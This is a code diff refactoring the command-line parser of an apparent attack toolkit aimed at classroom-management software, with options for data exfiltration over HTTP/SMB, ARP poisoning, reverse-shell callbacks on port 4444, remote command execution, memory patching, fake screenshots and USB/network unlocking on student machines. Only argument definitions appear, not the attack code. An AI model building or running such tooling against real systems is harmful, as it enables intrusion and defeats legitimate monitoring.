@@ -508,7 +659,10 @@ def build_parser():
 
     s = sub.add_parser("student")
     s.add_argument("--server", default="127.0.0.1:9003")
-    s.add_argument("--ip"); s.add_argument("--user"); s.add_argument("--pc"); s.add_argument("--mac")
+    s.add_argument("--ip")
+    s.add_argument("--user")
+    s.add_argument("--pc")
+    s.add_argument("--mac")
     s.add_argument("--seat", type=int, default=10)
     s.add_argument("--heartbeat", type=float, default=0)
     s.add_argument("--jpeg", default=None)
@@ -523,46 +677,35 @@ def build_parser():
     z.add_argument("--cmd", action="append", default=[])
     z.add_argument("--exfil", default="http", choices=["http", "smb", "none"])
     z.add_argument("--http-bind", default="0.0.0.0:8080")
-    z.add_argument("--http-url"); z.add_argument("--smb-share")
+    z.add_argument("--http-url")
+    z.add_argument("--smb-share")
     z.add_argument("--policy", default="none", choices=["none", "clear", "default"])
     z.add_argument("--wait", type=float, default=120)
     z.add_argument("--linger", type=float, default=5)
     z.set_defaults(func=cmd_zero)
 
     m = sub.add_parser("mmpc")
-    m.add_argument("--host", default="127.0.0.1")
-    m.add_argument("--targets", default="",
-                   help="批量目标：逗号/分号/空格分隔，支持 10.0.0.5-20 或 10.0.0.5-10.0.0.9")
-    m.add_argument("--port", type=int, default=9030)
+    _add_target_args(m, 9030, 1.5)
     m.add_argument("--type", default=None)
-    m.add_argument("--preset", default=None,
-                   help="执行预设组合（见 --list-presets）")
+    m.add_argument("--preset", default=None, help="执行预设组合（见 --list-presets）")
     m.add_argument("--workers", type=int, default=16,
                    help="批量并发目标数（同一目标内步骤仍按序）")
     m.add_argument("--list-presets", action="store_true")
-    m.add_argument("--yes", action="store_true",
-                   help="预设风险为高/极高时确认已获授权")
-    m.add_argument("--json", default=None)
-    m.add_argument("--field", action="append", default=[])
+    m.add_argument("--yes", action="store_true", help="预设风险为高/极高时确认已获授权")
+    m.add_argument("--field", action="append", default=[], help="字段 name=value，可重复")
     m.add_argument("--reply", action="store_true")
-    m.add_argument("--timeout", type=float, default=1.5)
     m.set_defaults(func=cmd_mmpc)
 
     r = sub.add_parser("mmpc-regress")
     r.add_argument("outdir", nargs="?", default=".")
     r.set_defaults(func=cmd_regress)
 
-    l = sub.add_parser("liss")
-    l.add_argument("--host", default="127.0.0.1")
-    l.add_argument("--targets", default="",
-                   help="批量目标：逗号/分号/空格分隔，支持 10.0.0.5-20 或 10.0.0.5-10.0.0.9")
-    l.add_argument("--port", type=int, default=8045)
-    l.add_argument("--type", default="check-liss-sdk")
-    l.add_argument("--json", default=None)
-    l.add_argument("--timeout", type=float, default=1.2)
-    l.add_argument("--probe", action="store_true")
-    l.add_argument("--outdir", default="probe8045_output")
-    l.set_defaults(func=cmd_liss)
+    ls = sub.add_parser("liss")
+    _add_target_args(ls, 8045, 1.2)
+    ls.add_argument("--type", default="check-liss-sdk")
+    ls.add_argument("--probe", action="store_true")
+    ls.add_argument("--outdir", default="probe8045_output")
+    ls.set_defaults(func=cmd_liss)
 
     a = sub.add_parser("arp")
     a.add_argument("action", choices=["poison", "restore", "lab"])
@@ -600,13 +743,11 @@ def build_parser():
     ag.add_argument("--local-ip", default=None, help="本机回连地址（多网卡时指定）")
     ag.add_argument("--no-auto-port", action="store_true", help="关闭自动端口")
     ag.add_argument("--http-port", type=int, default=8080)
-    ag.add_argument("--exfil-port", type=int, default=0)
     ag.add_argument("--rev-port", type=int, default=4444)
     ag.add_argument("--wait", type=int, default=120, help="等待反连秒数")
     ag.add_argument("--mode", default="powershell", choices=["powershell", "python"],
                     help="目标端脚本模式")
-    ag.add_argument("--interp", default="auto",
-                    choices=["auto", "python", "py -3", "python3"],
+    ag.add_argument("--interp", default="auto", choices=["auto", "python", "py -3", "python3"],
                     help="python 模式下使用的解释器")
     ag.add_argument("--info", action="store_true", help="打印目标身份信息")
     ag.add_argument("--exec", dest="exec_cmd", action="append", metavar="CMD")
@@ -619,28 +760,33 @@ def build_parser():
 
     pa = sub.add_parser("patch")
     pa.add_argument("--dir", default=".")
-    pa.add_argument("--list", action="store_true")
-    pa.add_argument("--verify", action="store_true")
-    pa.add_argument("--apply", default=None)
-    pa.add_argument("--apply-safe", action="store_true",
+    # 所有操作互斥：否则同时给 --apply 与 --restore 时后者会被静默忽略
+    op = pa.add_mutually_exclusive_group()
+    op.add_argument("--list", action="store_true", help="列出可应用项与当前状态")
+    op.add_argument("--verify", action="store_true", help="打印完整体检报告")
+    op.add_argument("--apply", default=None, help="应用指定 key（逗号分隔）")
+    op.add_argument("--apply-safe", action="store_true",
                     help="应用全部文件方案与扩展目标（不含需停服务的 MMPC 文件 patch）")
-    pa.add_argument("--restore", default=None)
-    pa.add_argument("--backups", action="store_true", help="列出 .bak 备份")
-    pa.add_argument("--rollback-all", action="store_true", help="用全部 .bak 回滚")
-    pa.add_argument("--export", default=None, help="导出 JSON 报告，- 表示标准输出")
-    pa.add_argument("--mem", default=None)
-    pa.add_argument("--mem-restore", default=None)
-    pa.add_argument("--mmpc-file", action="store_true")
-    pa.add_argument("--fake-screen", default=None)
-    pa.add_argument("--usb-unlock", action="store_true")
-    pa.add_argument("--net-unlock", action="store_true")
+    op.add_argument("--restore", default=None, help="还原指定 key（逗号分隔）")
+    op.add_argument("--backups", action="store_true", help="列出 .bak 备份")
+    op.add_argument("--rollback-all", action="store_true", help="用全部 .bak 回滚")
+    op.add_argument("--export", default=None, help="导出 JSON 报告，- 表示标准输出")
+    op.add_argument("--mem", default=None, help="内存补丁：key 或编号（如 maxconnect / ⑥）")
+    op.add_argument("--mem-restore", default=None, help="还原内存补丁：key 或编号")
+    op.add_argument("--mmpc-file", action="store_true")
+    op.add_argument("--fake-screen", default=None, help="假截图：BMP 路径")
+    op.add_argument("--usb-unlock", action="store_true")
+    op.add_argument("--net-unlock", action="store_true")
+    op.add_argument("--crypto-read", action="store_true")
+    op.add_argument("--crypto-set", default=None)
+    op.add_argument("--broadcast", nargs=2, metavar=("IN", "OUT"))
+    pa.add_argument("--scheme", default="E", choices=["B", "C", "E"])
     pa.add_argument("--conf", default="core.conf")
     pa.add_argument("--student-exe", default=None)
-    pa.add_argument("--crypto-read", action="store_true")
-    pa.add_argument("--crypto-set", default=None)
-    pa.add_argument("--broadcast", nargs=2, metavar=("IN", "OUT"))
-    pa.add_argument("--scheme", default="E", choices=["B", "C", "E"])
     pa.add_argument("--dry-run", action="store_true")
+    pa.add_argument("--allow-unverified", action="store_true",
+                    help="允许写入尚未通过真机验证的 payload（当前仅假截图），"
+                         "会破坏学生端内存，只应在虚拟机里实验")
     pa.set_defaults(func=cmd_patch)
 
     pc = sub.add_parser("pcap")
@@ -652,6 +798,11 @@ def build_parser():
     return p
 
 
+def _cmd_gui(_args):
+    from .gui import app as gui_app
+    return gui_app.main([])
+
+
 def main(argv=None):
     parser = build_parser()
     args = parser.parse_args(argv)
@@ -659,7 +810,7 @@ def main(argv=None):
         return args.func(args) or 0
     except KeyboardInterrupt:
         return 130
-    except Exception as exc:
+    except Exception as exc:                                      # noqa: BLE001
         print("error: %s" % exc, file=sys.stderr)
         return 1
 
